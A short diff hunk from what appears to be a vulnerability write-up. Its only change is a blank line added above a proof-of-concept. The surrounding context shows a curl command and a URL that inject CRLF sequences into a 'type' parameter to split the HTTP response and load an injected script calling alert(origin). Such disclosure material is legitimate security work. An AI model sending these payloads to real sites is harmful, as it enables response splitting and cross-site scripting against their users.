@@ -133,6 +133,7 @@ curl -v "https://target.example.com/static/file?type=text/html%0d%0a%0d%0aBODY_T
 ```
 
 **POC:**
+
 ```
 https://target.example.com/static/file?type=text%2Fhtml%0d%0a%0d%0a%3Cscript+src%3D%22%2Fstatic%2Ffile%3Ftype%3Dtext%2Fjavascript%250d%250aContent-Length%3A%2013%250d%250a%250d%250aalert(origin)%22%3E%3C%2Fscript%3E
 ```
